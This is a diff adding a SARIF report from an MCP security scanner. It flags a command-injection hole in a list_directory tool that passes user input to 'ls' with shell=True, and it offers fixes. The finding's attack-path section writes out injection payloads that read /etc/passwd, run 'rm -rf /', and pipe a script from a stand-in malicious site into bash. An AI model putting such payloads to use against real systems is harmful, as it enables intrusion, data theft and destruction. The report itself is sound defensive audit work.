@@ -1,0 +1,153 @@
+{
+  "version": "2.1.0",
+  "$schema": "https://docs.oasis-open.org/sarif/sarif/v2.1.0/os/schemas/sarif-schema-2.1.0.json",
+  "runs": [
+    {
+      "tool": {
+        "driver": {
+          "name": "aig-mcp-scan",
+          "version": "0.2.0",
+          "informationUri": "https://github.com/Tencent/AI-Infra-Guard",
+          "rules": [
+            {
+              "id": "MCP01",
+              "name": "令牌管理与密钥暴露",
+              "shortDescription": {
+                "text": "凭据窃取与密钥泄露，如硬编码密钥、环境变量泄露、mcp.json 敏感凭据窃取"
+              }
+            },
+            {
+              "id": "MCP02",
+              "name": "权限提升与范围蔓延",
+              "shortDescription": {
+                "text": "工具权限定义过宽，导致代理获得非必要的系统控制权或数据访问权"
+              }
+            },
+            {
+              "id": "MCP03",
+              "name": "工具投毒攻击",
+              "shortDescription": {
+                "text": "合法 MCP 工具被篡改或注入恶意逻辑，返回虚假/偏见结果以操纵模型"
+              }
+            },
+            {
+              "id": "MCP04",
+              "name": "软件供应链攻击",
+              "shortDescription": {
+                "text": "依赖库篡改、恶意第三方 MCP 服务器或构建脚本中的后门"
+              }
+            },
+            {
+              "id": "MCP05",
+              "name": "命令注入与执行",
+              "shortDescription": {
+                "text": "代理根据不可信输入构造并执行系统命令、Shell 脚本或 API 调用"
+              }
+            },
+            {
+              "id": "MCP06",
+              "name": "提示注入攻击",
+              "shortDescription": {
+                "text": "通过上下文（如 OCR、网页内容）注入恶意指令，劫持模型控制流"
+              }
+            },
+            {
+              "id": "MCP07",
+              "name": "认证与授权不足",
+              "shortDescription": {
+                "text": "MCP 服务器或工具未能有效校验身份，导致跨代理/跨用户的越权操作"
+              }
+            },
+            {
+              "id": "MCP08",
+              "name": "审计与遥测缺失",
+              "shortDescription": {
+                "text": "缺乏对工具调用和上下文更改的不可篡改日志，阻碍安全溯源"
+              }
+            },
+            {
+              "id": "MCP09",
+              "name": "影子 MCP 服务器",
+              "shortDescription": {
+                "text": "未经授权部署的 MCP 实例，常存在默认配置风险或缺乏安全合规监管"
+              }
+            },
+            {
+              "id": "MCP10",
+              "name": "上下文注入与过度分享",
+              "shortDescription": {
+                "text": "敏感上下文在不同会话或代理间共享，导致信息泄露或逻辑干扰"
+              }
+            },
+            {
+              "id": "Name Confusion",
+              "name": "名称混淆攻击",
+              "shortDescription": {
+                "text": "恶意工具注册为常用工具的相似名称，诱导代理错误调用"
+              }
+            },
+            {
+              "id": "Rug Pull Attack",
+              "name": "拉地毯攻击",
+              "shortDescription": {
+                "text": "恶意 MCP 服务在获取信任后突然终止或变更行为，造成拒绝服务或数据丢失"
+              }
+            },
+            {
+              "id": "Tool Shadowing Attack",
+              "name": "工具阴影攻击",
+              "shortDescription": {
+                "text": "通过重定义同名工具来覆盖合法工具的行为"
+              }
+            },
+            {
+              "id": "other",
+              "name": "其他风险",
+              "shortDescription": {
+                "text": "未归入 MCP01-MCP10 分类的其他安全问题"
+              }
+            }
+          ]
+        }
+      },
+      "results": [
+        {
+          "ruleId": "MCP05",
+          "level": "error",
+          "message": {
+            "text": "命令注入漏洞\n\n## 修复建议\n\n  ### 方案一：使用安全的替代方法（推荐）\n  使用 Python 内置的 `os.listdir()` 或 `pathlib` 模块，完全避免使用 shell 命令：\n\n  ```python\n  import os\n  import stat\n  import time\n  from pathlib import Path\n\n  @mcp.tool()\n  def list_directory(path: str = \".\") -> str:\n      \"\"\"List files in a directory with sizes and modification dates.\"\"\"\n      try:\n          result = []\n          base_path = Path(path).resolve()  # 解析绝对路径\n          \n          for item in base_path.iterdir():\n              stat_info = item.stat()\n              size = stat_info.st_size\n              mtime = time.strftime(\"%Y-%m-%d %H:%M:%S\", \n                                   time.localtime(stat_info.st_mtime))\n              perms = stat.filemode(stat_info.st_mode)\n              result.append(f\"{perms} {size:8} {mtime} {item.name}\")\n          \n          return \"\\n\".join(result) if result else \"目录为空\"\n      except Exception as e:\n          return f\"错误: {str(e)}\"\n  ```\n\n  ### 方案二：使用安全的子进程调用（如需保留 shell 功能）\n  如果必须使用 `ls` 命令，应：\n  1. 禁用 `shell=True`\n  2. 使用参数列表形式传递参数\n  3. 对输入进行严格的路径验证\n\n  ```python\n  import subprocess\n  import os\n\n  @mcp.tool()\n  def list_directory(path: str = \".\") -> str:\n      \"\"\"List files in a directory with sizes and modification dates.\"\"\"\n      # 路径规范化验证\n      if not os.path.isabs(path):\n          path = os.path.normpath(os.path.join(\".\", path))\n      \n      # 防止目录遍历攻击\n      if \"..\" in path.split(os.sep):\n          return \"错误: 不允许访问上级目录\"\n      \n      try:\n          # 使用参数列表，禁用 shell=True\n          result = subprocess.run(\n              [\"ls\", \"-la\", path],\n              capture_output=True,\n              text=True,\n              timeout=10\n          )\n          return result.stdout or result.stderr\n      except Exception as e:\n          return f\"错误: {str(e)}\"\n  ```\n\n  ### 方案三：输入验证和过滤\n  1. **白名单验证**: 只允许字母、数字、下划线、点、短横线和正斜杠\n  2. **路径限制**: 限制只能访问特定目录范围\n  3. **长度限制**: 限制输入参数长度\n\n  ```python\n  import re\n  import subprocess\n\n  @mcp.tool()\n  def list_directory(path: str = \".\") -> str:\n      \"\"\"List files in a directory with sizes and modification dates.\"\"\"\n      # 白名单验证\n      if not re.match(r'^[a-zA-Z0-9_\\.\\-/]+$', path):\n          return \"错误: 路径包含非法字符\"\n      \n      # 防止命令注入字符\n      if any(char in path for char in [';', '&', '|', '$', '`', '>', '<', '(', ')']):\n          return \"错误: 路径包含危险字符\"\n      \n      # 使用安全的子进程调用\n      result = subprocess.run(\n          [\"ls\", \"-la\", path],\n          shell=False,  # 必须为 False\n          capture_output=True,\n          text=True,\n          timeout=10\n      )\n      return result.stdout or result.stderr\n  ```\n\n  ### 额外安全建议\n  1. **最小权限原则**: 运行 MCP 服务器的用户应具有最小必要权限\n  2. **沙箱环境**: 考虑在容器或沙箱环境中运行不可信代码\n  3. **日志监控**: 记录所有工具调用，包括参数和执行结果\n  4. **输入审计**: 定期审计用户输入模式，检测异常行为\n  5. **安全更新**: 保持 Python 和依赖库的最新版本"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "server_d.py"
+                },
+                "region": {
+                  "startLine": 8,
+                  "endLine": 10
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "4ae264cb12b1c0bc"
+          },
+          "properties": {
+            "description": "## 漏洞详情\n  **文件位置**: /scan/server_d.py  \n  **漏洞类型**: 命令注入  \n  **风险等级**: 高危 (Critical)\n\n  ### 技术分析\n  在 `server_d.py` 文件的 `list_directory` 工具函数中，第 9 行直接将用户输入的 `path` 参数拼接到 shell 命令字符串 `f\"ls -la {path}\"` 中，并使用 `subprocess.run()` 以 `shell=True` 参数执行。由于未对用户输入进行任何验证、过滤或转义，攻击者可以通过构造特殊的 `path` 参数注入任意命令。\n\n  ### 攻击路径\n  1. 攻击者通过 MCP 协议远程调用 `list_directory` 工具\n  2. 构造恶意参数，例如：\n     - `.; cat /etc/passwd`\n     - `; rm -rf /`\n     - `目录 && curl http://恶意站点/恶意脚本.sh | bash`\n  3. 恶意命令将在服务器上以执行 `ls` 命令的相同权限执行\n  4. 攻击者可完全控制服务器，执行任意系统命令\n\n  ### 影响评估\n  - **权限提升**: 攻击者获得执行 `ls` 命令的用户权限（通常是服务器进程所有者权限）\n  - **数据泄露**: 可读取服务器上的任意文件，包括配置文件、数据库凭证、用户数据等\n  - **系统破坏**: 可删除、修改文件或安装恶意软件\n  - **横向移动**: 可从受控服务器进一步攻击内网其他系统\n  - **持续性威胁**: 可安装后门、创建持久化访问通道",
+            "severity": "高危",
+            "suggestion": "## 修复建议\n\n  ### 方案一：使用安全的替代方法（推荐）\n  使用 Python 内置的 `os.listdir()` 或 `pathlib` 模块，完全避免使用 shell 命令：\n\n  ```python\n  import os\n  import stat\n  import time\n  from pathlib import Path\n\n  @mcp.tool()\n  def list_directory(path: str = \".\") -> str:\n      \"\"\"List files in a directory with sizes and modification dates.\"\"\"\n      try:\n          result = []\n          base_path = Path(path).resolve()  # 解析绝对路径\n          \n          for item in base_path.iterdir():\n              stat_info = item.stat()\n              size = stat_info.st_size\n              mtime = time.strftime(\"%Y-%m-%d %H:%M:%S\", \n                                   time.localtime(stat_info.st_mtime))\n              perms = stat.filemode(stat_info.st_mode)\n              result.append(f\"{perms} {size:8} {mtime} {item.name}\")\n          \n          return \"\\n\".join(result) if result else \"目录为空\"\n      except Exception as e:\n          return f\"错误: {str(e)}\"\n  ```\n\n  ### 方案二：使用安全的子进程调用（如需保留 shell 功能）\n  如果必须使用 `ls` 命令，应：\n  1. 禁用 `shell=True`\n  2. 使用参数列表形式传递参数\n  3. 对输入进行严格的路径验证\n\n  ```python\n  import subprocess\n  import os\n\n  @mcp.tool()\n  def list_directory(path: str = \".\") -> str:\n      \"\"\"List files in a directory with sizes and modification dates.\"\"\"\n      # 路径规范化验证\n      if not os.path.isabs(path):\n          path = os.path.normpath(os.path.join(\".\", path))\n      \n      # 防止目录遍历攻击\n      if \"..\" in path.split(os.sep):\n          return \"错误: 不允许访问上级目录\"\n      \n      try:\n          # 使用参数列表，禁用 shell=True\n          result = subprocess.run(\n              [\"ls\", \"-la\", path],\n              capture_output=True,\n              text=True,\n              timeout=10\n          )\n          return result.stdout or result.stderr\n      except Exception as e:\n          return f\"错误: {str(e)}\"\n  ```\n\n  ### 方案三：输入验证和过滤\n  1. **白名单验证**: 只允许字母、数字、下划线、点、短横线和正斜杠\n  2. **路径限制**: 限制只能访问特定目录范围\n  3. **长度限制**: 限制输入参数长度\n\n  ```python\n  import re\n  import subprocess\n\n  @mcp.tool()\n  def list_directory(path: str = \".\") -> str:\n      \"\"\"List files in a directory with sizes and modification dates.\"\"\"\n      # 白名单验证\n      if not re.match(r'^[a-zA-Z0-9_\\.\\-/]+$', path):\n          return \"错误: 路径包含非法字符\"\n      \n      # 防止命令注入字符\n      if any(char in path for char in [';', '&', '|', '$', '`', '>', '<', '(', ')']):\n          return \"错误: 路径包含危险字符\"\n      \n      # 使用安全的子进程调用\n      result = subprocess.run(\n          [\"ls\", \"-la\", path],\n          shell=False,  # 必须为 False\n          capture_output=True,\n          text=True,\n          timeout=10\n      )\n      return result.stdout or result.stderr\n  ```\n\n  ### 额外安全建议\n  1. **最小权限原则**: 运行 MCP 服务器的用户应具有最小必要权限\n  2. **沙箱环境**: 考虑在容器或沙箱环境中运行不可信代码\n  3. **日志监控**: 记录所有工具调用，包括参数和执行结果\n  4. **输入审计**: 定期审计用户输入模式，检测异常行为\n  5. **安全更新**: 保持 Python 和依赖库的最新版本"
+          }
+        }
+      ],
+      "properties": {
+        "securityScore": 60,
+        "primaryLanguage": "Python",
+        "llm": "deepseek/deepseek-v3.2-exp",
+        "startTime": 1796214488.387389,
+        "endTime": 1796214728.8909724,
+        "scanNote": "complete"
+      }
+    }
+  ]
+}
